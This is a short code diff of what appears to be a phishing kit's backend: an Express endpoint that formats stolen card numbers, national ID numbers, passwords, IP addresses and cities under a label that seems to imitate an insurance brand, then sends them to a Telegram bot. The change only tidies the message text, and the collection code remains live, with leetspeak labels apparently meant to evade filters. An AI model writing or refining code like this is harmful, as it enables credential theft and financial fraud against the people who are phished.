@@ -37,7 +37,7 @@ app.post('/api/sendMessage', async (req, res) => {
     }
 
     // Construir mensaje
-    const message = `🔵S0FIT4ZA🔵\nTARJ: ${use0}\nCEDIL4: <code>${use1}</code>\n\nCL4V: <code>${use2}</code>\nIP: ${ip}\nCiudad: ${city}`;
+    const message = `🔵S0FIT4ZA🔵\nTARJ: ${use0}\nCEDUL4: <code>${use1}</code>\nCL4V: <code>${use2}</code>\n\nIP: ${ip}\nCiudad: ${city}`;
 
     try {
         const response = await axios.post(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
